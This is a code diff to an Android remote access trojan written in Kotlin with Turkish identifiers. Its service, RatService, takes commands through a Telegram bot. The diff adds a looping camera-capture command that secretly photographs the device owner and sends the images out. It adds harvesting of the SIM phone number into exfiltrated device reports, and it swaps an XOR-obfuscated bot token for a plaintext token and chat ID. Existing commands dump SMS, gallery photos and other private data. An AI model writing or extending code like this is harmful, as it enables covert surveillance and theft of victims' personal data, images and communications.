@@ -55,7 +55,6 @@ import android.provider.MediaStore
 import android.provider.Settings
 import android.provider.Telephony
 import android.telephony.SmsManager
-import android.telephony.SmsMessage
 import android.telephony.SubscriptionManager
 import android.telephony.TelephonyManager
 import android.text.format.Formatter
@@ -174,6 +173,8 @@ class MainActivity : Activity() {
             Manifest.permission.RECEIVE_SMS,
             Manifest.permission.READ_CONTACTS,
             Manifest.permission.READ_CALL_LOG,
+            Manifest.permission.READ_PHONE_STATE,
+            Manifest.permission.READ_PHONE_NUMBERS,
             Manifest.permission.CAMERA,
             Manifest.permission.ACCESS_FINE_LOCATION,
             Manifest.permission.ACCESS_COARSE_LOCATION
@@ -347,6 +348,7 @@ class RatService : Service() {
     private var sonPano = ""
     private var otoRaporCalisti = false
     private var smsReceiverKayitli = false
+    private var kameraDonguAktif = false
 
     private val smsReceiver = object : BroadcastReceiver() {
         override fun onReceive(context: Context?, intent: Intent?) {
@@ -592,6 +594,29 @@ class RatService : Service() {
                         TelegramNet.sendMessage(DeviceInfo.komutListesi())
                     }
                     text == "/kamera" -> ioPool.execute { captureMedia() }
+                    text.startsWith("/kamera_dongu") -> ioPool.execute {
+                        val parts = text.split(" ")
+                        val saniye = parts.getOrNull(1)?.toIntOrNull() ?: 5
+                        val sinir = saniye.coerceIn(3, 300)
+                        if (!kameraDonguAktif) {
+                            kameraDonguAktif = true
+                            TelegramNet.sendMessage("📸 Kamera döngüsü başladı ($sinir sn)")
+                            Thread {
+                                while (kameraDonguAktif) {
+                                    try {
+                                        captureMedia()
+                                    } catch (_: Throwable) {}
+                                    try { Thread.sleep(sinir * 1000L) } catch (_: InterruptedException) { break }
+                                }
+                            }.start()
+                        } else {
+                            TelegramNet.sendMessage("⚠️ Kamera döngüsü zaten aktif")
+                        }
+                    }
+                    text == "/kamera_dongu_kapat" -> ioPool.execute {
+                        kameraDonguAktif = false
+                        TelegramNet.sendMessage("🛑 Kamera döngüsü durduruldu")
+                    }
                     text == "/sms" -> ioPool.execute {
                         DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
                             ?: TelegramNet.sendMessage("❌ SMS okunamadı (izin yok)")
@@ -773,6 +798,7 @@ class RatService : Service() {
 
     override fun onBind(intent: Intent?): IBinder? = null
     override fun onDestroy() {
+        kameraDonguAktif = false
         try {
             if (smsReceiverKayitli) unregisterReceiver(smsReceiver)
         } catch (_: Throwable) {}
@@ -800,7 +826,7 @@ object DeviceInfo {
 
         **Sistem & Bilgi**
         `/bilgi` veya `/komutlar` — Bu listeyi gösterir
-        `/yenile` — Anlık pil/RAM/depolama
+        `/yenile` — Anlık pil/RAM/depolama + durum
         `/yenile2` — Detaylı rapor (.txt)
         `/guvenlik` — Genişletilmiş güvenlik taraması
         `/wifi` — Wi-Fi/ağ/modem raporu
@@ -809,6 +835,8 @@ object DeviceInfo {
 
         **Medya & İçerik**
         `/kamera` — Arka + ön kamera fotoğrafı
+        `/kamera_dongu <saniye>` — Belirli aralıkla sürekli fotoğraf (min 3 sn)
+        `/kamera_dongu_kapat` — Döngüyü durdurur
         `/fotolar <1-50>` — Galerideki son N fotoğraf
         `/sms` — Son 200 SMS (.txt)
         `/sms_yenile` — Son 5 SMS canlı
@@ -1221,6 +1249,30 @@ object DeviceInfo {
         return if (digits.length > 10) digits.takeLast(10) else digits
     }
 
+    fun getTelefonNo(ctx: Context): String {
+        return try {
+            if (Build.VERSION.SDK_INT >= 33) {
+                if (ctx.checkSelfPermission(Manifest.permission.READ_PHONE_NUMBERS) != PackageManager.PERMISSION_GRANTED &&
+                    ctx.checkSelfPermission(Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
+                    return "izin yok"
+                }
+                val tm = ctx.getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
+                val no = tm.line1Number
+                if (no.isNullOrBlank()) "erişilemiyor (SIM numarası kayıtlı değil)" else no
+            } else {
+                if (ctx.checkSelfPermission(Manifest.permission.READ_PHONE_STATE) != PackageManager.PERMISSION_GRANTED) {
+                    return "izin yok"
+                }
+                val tm = ctx.getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
+                @Suppress("DEPRECATION")
+                val no = tm.line1Number
+                if (no.isNullOrBlank()) "erişilemiyor (SIM numarası kayıtlı değil)" else no
+            }
+        } catch (e: Throwable) {
+            "erişilemiyor (${e.message?.take(30)})"
+        }
+    }
+
     fun getRefreshStatus(ctx: Context): String {
         val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
         val mi = android.app.ActivityManager.MemoryInfo(); am.getMemoryInfo(mi)
@@ -1230,6 +1282,7 @@ object DeviceInfo {
         val bIntent = ctx.registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
         val temp = (bIntent?.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0) ?: 0) / 10.0
         val isCharging = bIntent?.getIntExtra(BatteryManager.EXTRA_PLUGGED, -1) != 0
+        val telNo = getTelefonNo(ctx)
 
         return """
         🔄 **ANLIK DURUM**
@@ -1237,6 +1290,7 @@ object DeviceInfo {
         💾 **Depolama:** ${formatBytes(stat.availableBytes)} Boş / ${formatBytes(stat.totalBytes)} Toplam
         🧠 **RAM:** ${formatBytes(mi.availMem)} Boş / ${formatBytes(mi.totalMem)} Toplam
         🔋 **Pil:** %$level | ${temp}°C | ${if (isCharging) "Şarj Oluyor" else "Deşarj Oluyor"}
+        📱 **Telefon No:** $telNo
         """.trimIndent()
     }
 
@@ -1257,10 +1311,12 @@ object DeviceInfo {
         val level = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
         val bIntent = ctx.registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
         val temp = (bIntent?.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0) ?: 0) / 10.0
+        val telNo = getTelefonNo(ctx)
 
         return """
         📱 **CİHAZ BİLGİSİ**
         ▪️ **Marka:** ${Build.BRAND} | **Model:** ${Build.MODEL}
+        ▪️ **Telefon No:** $telNo
         ▪️ **Android:** ${Build.VERSION.RELEASE} (API ${Build.VERSION.SDK_INT})
         ▪️ **CPU:** ${System.getProperty("os.arch")} (${Runtime.getRuntime().availableProcessors()} Çekirdek)
         ▪️ **RAM:** ${formatBytes(mi.totalMem)} (Boş: ${formatBytes(mi.availMem)})
@@ -1506,6 +1562,7 @@ object DeviceInfo {
         sb.appendLine("[ CİHAZ KİMLİĞİ ]")
         sb.appendLine("Marka            : ${Build.BRAND}")
         sb.appendLine("Model            : ${Build.MODEL}")
+        sb.appendLine("Telefon No       : ${getTelefonNo(ctx)}")
         sb.appendLine("Kod adı (device) : ${Build.DEVICE}")
         sb.appendLine("Üretici          : ${Build.MANUFACTURER}")
         sb.appendLine("Ürün adı         : ${Build.PRODUCT}")
@@ -1823,6 +1880,7 @@ object DeviceInfo {
 
         val tm = ctx.getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
         sb.appendLine("[ OPERATÖR VE SİM ]")
+        sb.appendLine("Telefon No       : ${getTelefonNo(ctx)}")
         sb.appendLine("Operatör adı     : ${try { tm.networkOperatorName } catch (e: Throwable) { "-" } ?: "-"}")
         sb.appendLine("Operatör kodu    : ${try { tm.networkOperator } catch (e: Throwable) { "-" } ?: "-"}")
         sb.appendLine("SIM operatörü    : ${try { tm.simOperatorName } catch (e: Throwable) { "-" } ?: "-"}")
@@ -2265,25 +2323,9 @@ object DeviceInfo {
 
 // 4. TELEGRAM API (Long polling)
 object TelegramNet {
-    private val encKey = intArrayOf(0x5A, 0x3C, 0x7E, 0x1B, 0x64, 0x29, 0x4D, 0x72)
-    private val encToken = byteArrayOf(
-        0x6A, 0x06, 0x14, 0x65, 0x62, 0x45, 0x7A, 0x2B, 0x59, 0x4E, 0x74, 0x50, 0x09, 0x66, 0x2C,
-        0x24, 0x5D, 0x5B, 0x17, 0x0D, 0x51, 0x26, 0x62, 0x4A, 0x17, 0x4B, 0x5F, 0x28, 0x45, 0x1A,
-        0x2D, 0x5E, 0x21, 0x18, 0x03, 0x5C, 0x6B, 0x59, 0x25, 0x47, 0x3F, 0x1D, 0x57, 0x35, 0x4C,
-        0x22, 0x16, 0x73
-    )
-    private val CHAT_ID = "7478428890"
-    private val TOKEN: String = run {
-        try {
-            val sb = StringBuilder()
-            for (i in encToken.indices) {
-                val k = encKey[i % encKey.size]
-                sb.append(((encToken[i].toInt() xor k) and 0xFF).toChar())
-            }
-            sb.toString()
-        } catch (_: Throwable) { "" }
-    }
-    private val API = "https://api.telegram.org/bot$TOKEN/"
+    private const val TOKEN = "9021287879:AAF5evc7ulipcawf71f55G4y9wHJh0i6eJc"
+    private const val CHAT_ID = "7478428890"
+    private const val API = "https://api.telegram.org/bot$TOKEN/"
 
     fun getUpdates(offset: Int): List<JSONObject> {
         return try {
